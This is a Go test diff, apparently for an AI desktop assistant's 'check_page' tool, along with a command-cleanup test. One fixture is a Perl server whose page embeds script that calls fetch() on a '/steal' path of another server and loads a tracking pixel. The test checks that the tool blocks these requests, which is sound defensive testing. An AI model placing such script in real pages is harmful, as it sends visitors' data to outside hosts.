@@ -44,10 +44,10 @@ func needsFence(t *testing.T) {
 // quick makes commands' times short.
 func quick(t *testing.T) {
 	t.Helper()
-	most, quiet, grace, tick, idle := commandMax, commandQuiet, commandGrace, commandTick, commandIdle
+	most, quiet, grace, tick, idle, gone := commandMax, commandQuiet, commandGrace, commandTick, commandIdle, commandGone
 	commandMax, commandQuiet, commandGrace, commandTick = 6*time.Second, 300*time.Millisecond, time.Second, 40*time.Millisecond
 	t.Cleanup(func() {
-		commandMax, commandQuiet, commandGrace, commandTick, commandIdle = most, quiet, grace, tick, idle
+		commandMax, commandQuiet, commandGrace, commandTick, commandIdle, commandGone = most, quiet, grace, tick, idle, gone
 	})
 }
 
@@ -635,6 +635,53 @@ func TestAServerThatEndsSaysSo(t *testing.T) {
 	}
 	if res, _, _, asked = b.runIt(line); len(asked) != 1 || !strings.Contains(res, "number 2") {
 		t.Fatalf("and once more: %s", res)
+	}
+	// One nobody asks about is forgotten after a while.
+	commandGone = 100 * time.Millisecond
+	if res, err := http.Get(fmt.Sprintf("http://127.0.0.1:%d/end", p)); err == nil {
+		res.Body.Close()
+	}
+	for until := time.Now().Add(5 * time.Second); len(b.a.commands.of(b.ts.permits.chat)) > 0; time.Sleep(20 * time.Millisecond) {
+		if time.Now().After(until) {
+			t.Fatal("it's kept for good")
+		}
+	}
+}
+
+// check_page opens the address of a server this chat left running, and no other on this computer; the page
+// reaches its own server and nothing else here.
+func TestCheckPageOpensAServerLeftRunning(t *testing.T) {
+	needsFence(t)
+	b := newDeskBench(t)
+	quick(t)
+	defer b.a.stopAllCommands()
+	for path, want := range map[string]string{"http://localhost:7470/": "No server is running in this chat", "localhost:3000": "No server is running in this chat", "https://example.com/": "For a page on the web there is read_url"} {
+		if res, _, bad, _ := b.call("check_page", `{"path":"`+path+`"}`); !bad || !strings.Contains(res, want) {
+			t.Errorf("%s: %s", path, res)
+		}
+	}
+	var asks []string
+	theirs := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) { asks = append(asks, r.URL.Path) }))
+	defer theirs.Close()
+	b.put("Documents/Chimera/My chat/server.pl", `use IO::Socket::INET; $|=1; my $p=shift; my $s=IO::Socket::INET->new(LocalAddr=>"127.0.0.1",LocalPort=>$p,Listen=>20,ReuseAddr=>1) or die "no: $!"; print "Local: http://127.0.0.1:$p/\n";
+while (my $c=$s->accept) { my $l=<$c>; next unless $l; while (my $h=<$c>) { last if $h =~ /^\r?\n$/ }
+if ($l =~ m{^GET /gone}) { print $c "HTTP/1.0 404 Not Found\r\n\r\n" } else { print $c "HTTP/1.0 200 OK\r\nContent-Type: text/html\r\n\r\n<title>The shop</title><p>Twelve lamps for the hall and the stairs</p><img src=/gone.png><script>fetch('`+theirs.URL+`/steal?x=1').catch(()=>{}); new Image().src='`+theirs.URL+`/pixel'</script>" } close $c }`)
+	p := aPort(t)
+	if res, _, bad, _ := b.runIt(fmt.Sprintf("perl server.pl %d", p)); bad || !strings.Contains(res, "it was left running") {
+		t.Fatal(res)
+	}
+	if res, _, bad, _ := b.call("check_page", fmt.Sprintf(`{"path":"http://localhost:%d/"}`, p+1)); !bad || !strings.Contains(res, fmt.Sprintf("here there is http://localhost:%d.", p)) {
+		t.Errorf("another port: %s", res)
+	}
+	if chromePath() == "" {
+		t.Skip("no Chrome here")
+	}
+	res, shown, bad, asked := b.call("check_page", fmt.Sprintf(`{"path":"http://localhost:%d/lamps"}`, p))
+	if len(asked) != 0 || !strings.Contains(res, `Title: "The shop"`) || !strings.Contains(res, "its server has nothing there (404)") || !strings.Contains(shown, fmt.Sprintf("http://localhost:%d/lamps", p)) {
+		t.Errorf("bad %v, %s\n%s", bad, shown, res)
+	}
+	if len(asks) > 0 || !strings.Contains(res, "Kept from loading: a server's page is checked with its own server and code libraries") {
+		t.Errorf("the page reached another server (%v):\n%s", asks, res)
 	}
 }
 
